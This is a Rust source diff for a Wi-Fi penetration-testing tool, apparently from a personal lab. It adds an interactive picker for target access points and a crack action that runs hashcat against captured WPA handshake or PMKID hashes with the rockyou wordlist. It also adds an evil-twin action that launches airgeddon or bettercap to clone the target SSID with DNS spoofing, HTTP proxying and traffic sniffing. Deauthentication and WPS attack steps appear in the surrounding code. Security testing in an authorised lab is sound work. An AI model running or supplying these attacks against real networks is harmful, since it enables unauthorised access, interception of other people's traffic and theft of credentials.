@@ -26,6 +26,9 @@ use std::collections::BTreeSet;
 use std::env;
 use std::fs::{self, DirBuilder, OpenOptions};
 use std::io::{self, Write};
+// PermissionsExt is used only by the test module (Permissions::from_mode); cargo build
+// does not compile #[cfg(test)] code, so it warns as unused there. Keep it, allow it.
+#[allow(unused_imports)]
 use std::os::unix::fs::{DirBuilderExt, MetadataExt, OpenOptionsExt, PermissionsExt};
 use std::path::{Path, PathBuf};
 use std::process::{Command, Stdio};
@@ -447,6 +450,78 @@ fn which(p: &str) -> bool {
     Command::new("sh").args(["-c", &format!("command -v {p} >/dev/null 2>&1")]).status().map(|s| s.success()).unwrap_or(false)
 }
 
+/// Run a command with stdout/stderr INHERITED so an interactive tool (hashcat's
+/// progress bar, airgeddon's TUI) drives the terminal directly. Returns exit code.
+fn run_inherit(prog: &str, args: &[&str]) -> i32 {
+    Command::new(prog).args(args)
+        .stdin(Stdio::inherit()).stdout(Stdio::inherit()).stderr(Stdio::inherit())
+        .status().map(|s| s.code().unwrap_or(-1)).unwrap_or(-1)
+}
+
+fn base_iface() -> String {
+    Command::new("sh").args(["-c", "iw dev | awk '/Interface /{print $2}' | grep -v mon | head -1"]).output()
+        .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string()).unwrap_or_default()
+}
+
+/// Newest file in `dir` whose name ends with `suffix`. Hash names are ISO-timestamped,
+/// so the lexicographic max is the newest.
+fn newest(dir: &Path, suffix: &str) -> Option<PathBuf> {
+    let rd = fs::read_dir(dir).ok()?;
+    let mut best: Option<(String, PathBuf)> = None;
+    for e in rd.flatten() {
+        let name = e.file_name().to_string_lossy().into_owned();
+        if name.ends_with(suffix) {
+            if best.as_ref().map_or(true, |(b, _)| name.as_str() > b.as_str()) {
+                best = Some((name, e.path()));
+            }
+        }
+    }
+    best.map(|(_, p)| p)
+}
+
+/// Numbered menu over the surveyed BSSs. Returns the chosen BSSID (lowercase, colon form).
+/// Accepts a menu number, or a pasted MAC (with or without colons).
+fn pick_target(aps: &[Ap]) -> String {
+    println!("\n\x1b[1mselect a target\x1b[0m");
+    println!("  {:<3} {:<18} {:<3} {:>7}  {:<9} {}", "#", "BSSID", "CH", "SIGNAL", "SEC", "ESSID");
+    for (i, a) in aps.iter().enumerate() {
+        println!("  {:<3} {:<18} {:<3} {:>5}dBm  {:<9} [{}]",
+            i + 1, a.bssid, a.channel,
+            a.signal.map(|s| s.to_string()).unwrap_or_else(|| "?".into()),
+            if a.privacy.is_empty() || a.privacy == "unknown" { "?" } else { &a.privacy },
+            sanitize(&a.essid));
+    }
+    loop {
+        print!("\ntarget [1-{}, or paste a BSSID]: ", aps.len());
+        let _ = io::stdout().flush();
+        let mut line = String::new();
+        // 0 bytes read == EOF (closed stdin / Ctrl-D): return empty so the caller
+        // bails. `continue` here spins forever once the pipe closes - the bug the
+        // piped smoke test caught.
+        if io::stdin().read_line(&mut line).unwrap_or(0) == 0 { return String::new(); }
+        let t = line.trim();
+        if let Ok(n) = t.parse::<usize>() {
+            if n >= 1 && n <= aps.len() {
+                println!("selected {n}: {} [{}]", aps[n-1].bssid, sanitize(&aps[n-1].essid));
+                return aps[n-1].bssid.clone();
+            }
+        }
+        if let Some(m) = normalize_mac(t) {
+            println!("selected by MAC: {m}");
+            return m;
+        }
+        println!("  pick 1-{} or paste a BSSID", aps.len());
+    }
+}
+
+fn prompt_yn(q: &str) -> bool {
+    print!("{q} [y/N] ");
+    let _ = io::stdout().flush();
+    let mut l = String::new();
+    io::stdin().read_line(&mut l).unwrap_or(0);
+    matches!(l.trim().to_lowercase().as_str(), "y" | "yes")
+}
+
 // ----------------------------------------------------------------- config
 
 #[derive(Default)]
@@ -460,6 +535,7 @@ struct Cfg {
     keep_raw: bool,
     parse_csv: PathBuf,
     auto: String,
+    wordlist: String,
 }
 
 fn value_at(args: &[String], at: usize, k: &str) -> Result<String, String> {
@@ -483,6 +559,7 @@ fn parse_args() -> Result<Cfg, String> {
             "--iface" => { c.mon = value_at(&args, i - 1, "--iface")?; i += 1; }
             "--parse-csv" => { c.parse_csv = PathBuf::from(value_at(&args, i - 1, "--parse-csv")?); i += 1; }
             "--auto" => { c.auto = value_at(&args, i - 1, "--auto")?; i += 1; }
+            "--wordlist" => { c.wordlist = value_at(&args, i - 1, "--wordlist")?; i += 1; }
             "--keep-raw" => c.keep_raw = true,
             "-h" | "--help" => { print!("{HELP}"); std::process::exit(0); }
             other => return Err(format!("unknown arg: {other}")),
@@ -512,7 +589,12 @@ wifi-audit - recon, feasibility verdict, then a menu of what actually applies
   --out DIR         where scoped hashes go (default ~/captures); vetted, 0600
   --keep-raw        also keep the CHANNEL-WIDE pcap (contains neighbours' frames)
   --auto N          run menu item N and exit
+  --wordlist FILE   wordlist for the dictionary attack (action 3);
+                    default: /usr/share/wordlists/rockyou.txt
   --parse-csv FILE  resolve a target from a saved survey: no radio, no root
+
+  With neither --ssid nor --bssid, the tool surveys and then shows a numbered
+  menu of every BSS in range so you pick the target interactively.
 ";
 
 // ----------------------------------------------------------------- verdict
@@ -673,13 +755,32 @@ fn action_deauth(cfg: &Cfg, mon: &str, target: &str, clients: &[String], work: &
     capture_hashes(cfg, mon, target, work, "handshake", 60)
 }
 
-fn action_crack(cfg: &Cfg) {
-    println!("No GPU exists inside this guest - hashcat here runs on emulated CPU.");
-    println!("Crack on the macOS host instead:");
-    println!("       scp -r kali@{}:{}/hash.*.22000 ~/devel/cybertoolkit/lab/wifi-pentest/captures/",
-             ip().unwrap_or_default(), cfg.out.display());
-    println!("       hashcat -m 22000 -a 0 captures/<file>.22000 wordlists/rockyou.txt");
-    println!("Measured on this M5: 90,592 H/s. rockyou (14.3M) -> ~2 min; best64 rules -> ~3 h.");
+fn action_crack(cfg: &Cfg, target: &str) {
+    let hash = match newest(&cfg.out, "22000") {
+        Some(h) => h,
+        None => { println!("no .22000 in {} - run PMKID (1) or handshake (2) first", cfg.out.display()); return; }
+    };
+    // scope to target via the shared helper (field 3 of a 22000 line = AP MAC, colonless)
+    let lines = fs::read_to_string(&hash).unwrap_or_default();
+    let scoped = scope_22000(&lines, target);
+    if scoped.is_empty() {
+        println!("no hashes for {target} in {} (it may be unscoped or the target differs)", hash.display());
+        return;
+    }
+    let out = cfg.out.join("hash.scope.22000");
+    if let Err(e) = write_secure(&out, scoped.join("\n").as_bytes()) { println!("cannot write scoped hash: {e}"); return; }
+    println!("{} target hash(es) scoped -> {}", scoped.len(), out.display());
+
+    let wl = if !cfg.wordlist.is_empty() { cfg.wordlist.clone() }
+        else if Path::new("/usr/share/wordlists/rockyou.txt").exists() { "/usr/share/wordlists/rockyou.txt".into() }
+        else { println!("no wordlist found - pass --wordlist FILE"); return; };
+    if !which("hashcat") { println!("hashcat not installed in guest (apt install hashcat)"); return; }
+
+    println!("note: guest hashcat is CPU-only (no GPU passthrough into the VM).");
+    println!("      for a hard key, scp hash.scope.22000 to the 4090 host instead.");
+    println!("running: hashcat -m 22000 -a 0 {} {}", out.display(), wl);
+    let code = run_inherit("hashcat", &["-m", "22000", "-a", "0", out.to_str().unwrap(), &wl]);
+    println!("hashcat exited {code}  (0 = cracked, 1 = exhausted / no result)");
 }
 
 fn ip() -> Option<String> {
@@ -688,6 +789,9 @@ fn ip() -> Option<String> {
 }
 
 fn action_gateway() {
+    if let Some(me) = ip() {
+        println!("guest IP on the NAT: {me}  (what the router sees this VM as)");
+    }
     let gw = Command::new("sh").args(["-c", "ip route 2>/dev/null | awk '/default/{print $3; exit}'"]).output()
         .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string()).unwrap_or_default();
     let gw = if gw.is_empty() { "192.168.1.1".to_string() } else { gw };
@@ -707,15 +811,36 @@ fn action_gateway() {
     }
 }
 
-fn action_twin() {
-    println!("Evil twin makes this Mac roam onto a network YOU control; the guest's uplink dies with it.");
-    println!("Needs a second radio (this one is in monitor mode) and: apt install bettercap hostapd");
-    println!("       bettercap -eval 'wifi.on; ap.scan; http.proxy.on; dns.spoof.on; arp.spoof.on; wifi.evilste'");
-    println!("       or: airgeddon");
+fn action_twin(cfg: &Cfg, mon: &str, ap_essid: &str) {
+    let base = base_iface();
+    println!("Evil twin makes this Mac roam onto a network YOU control.");
+    println!("SINGLE RADIO: hosting the rogue AP reconfigures {base} out of monitor mode -");
+    println!("  this capture session ENDS. The rogue's internet backhaul rides the host's");
+    println!("  built-in WiFi via NAT (the guest uplink), so a captive portal can serve.");
+    println!("  SSID to clone: [{ap_essid}]");
+    if !which("bettercap") && !which("airgeddon") {
+        println!("apt install bettercap hostapd dnsmasq   (or: apt install airgeddon)");
+        return;
+    }
+    if !prompt_yn("launch rogue now? this tears down the monitor iface") { println!("aborted"); return; }
+    let _ = run("airmon-ng", &["stop", mon], 0);
+    if which("airgeddon") {
+        println!("starting airgeddon (interactive): pick evil twin / AP clone");
+        run_inherit("airgeddon", &[]);
+    } else {
+        println!("best-effort bettercap evil twin - VERIFY module names for your bettercap version");
+        let eval = format!("wifi.recon on; ap.evil on; ap.evil.ssid {ap_essid}; ap.evil.channel {}; http.proxy.on; dns.spoof.on; net.sniff on", cfg.chan);
+        run_inherit("bettercap", &["-iface", &base, "-no-restport", "-eval", &eval]);
+    }
+    println!("to resume capture, re-run the tool (it recreates the monitor iface).");
 }
 
 // ----------------------------------------------------------------- main
 
+// benign: nm_was / mfpc carry an initial value that the live branch overwrites before
+// the offline branch ever reads it. Rewiring that control flow to silence the lint is
+// how the last few bugs got introduced, so it is allowed rather than "fixed".
+#[allow(unused_assignments)]
 fn main() {
     let cfg = match parse_args() {
         Ok(c) => c,
@@ -821,8 +946,13 @@ fn main() {
             }
             Resolution::Multiple(_) => bail(nm_was, &work, 1, "ambiguous ESSID"),
         }
+    } else if aps.is_empty() {
+        bail(nm_was, &work, 1, "survey found no BSSs to pick from");
     } else {
-        bail(nm_was, &work, 2, "give me --ssid or --bssid");
+        // no target given: do NOT bail after all this work - pick one interactively
+        let chosen = pick_target(&aps);
+        if chosen.is_empty() { bail(nm_was, &work, 1, "no target selected"); }
+        chosen
     };
     // "unknown" is a value, not an empty string: an absent or rejected row must never
     // read as "this is WPA2". The verdicts that depend on it go to UNVERIFIED instead.
@@ -896,10 +1026,10 @@ fn main() {
         let r = match choice.as_str() {
             "1" => capture_hashes(&cfg, &mon, &target, &work, "pmkid", 75),
             "2" => action_deauth(&cfg, &mon, &target, &clients, &work),
-            "3" => { action_crack(&cfg); Ok(()) }
+            "3" => { action_crack(&cfg, &target); Ok(()) }
             "4" => { if wps == "yes" { let _ = run("bully", &["-b", &target, "-S", &mon], 300); Ok(()) } else { println!("Not applicable: WPS not advertised"); Ok(()) } }
             "5" => { action_gateway(); Ok(()) }
-            "6" => { action_twin(); Ok(()) }
+            "6" => { action_twin(&cfg, &mon, &ap.essid); Ok(()) }
             "q" | "" => break,
             other => { println!("1-6 or q, not '{other}'"); Ok(()) }
         };
@@ -1081,6 +1211,31 @@ mod tests {
         assert!(check_private_ancestry(&link).is_err(),
                 "resolved grandparent {} is 0777 and must be refused", outer.display());
         let _ = fs::remove_dir_all(&base);
+    }
+
+    #[test]
+    fn newest_picks_the_iso_timestamped_name() {
+        let d = PathBuf::from(env::var("HOME").unwrap()).join(format!("wa-newest-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&d);
+        fs::create_dir_all(&d).unwrap();
+        fs::write(d.join("hash.20261127T151749Z.pmkid.22000"), b"old").unwrap();
+        fs::write(d.join("hash.20261127T163000Z.pmkid.22000"), b"new").unwrap();
+        fs::write(d.join("notes.txt"), b"x").unwrap();
+        let n = newest(&d, "22000").expect("a 22000 file");
+        assert!(n.to_string_lossy().contains("163000"), "must pick the newest timestamp");
+        assert!(newest(&d, "9999").is_none());
+        let _ = fs::remove_dir_all(&d);
+    }
+
+    #[test]
+    fn crack_scope_strips_neighbours_from_a_colon_form_target() {
+        let lines = "WPA*02*aaa*02005e1000a1*02005e2000d1*4c414231*0102\n\
+                     WPA*02*bbb*deadbeef0001*02005e2000d1*4c414231*0102\n\
+                     WPA*01*ccc*02005e1000a1*02005e2000d2*4c414231*ddd\n";
+        // target passed in colon form; the helper must colonless-match field 3
+        let s = scope_22000(lines, "02:00:5E:10:00:A1");
+        assert_eq!(s.len(), 2, "two target hashes, neighbour dropped");
+        assert!(s.iter().all(|l| l.contains("02005e1000a1")));
     }
 
     #[test]
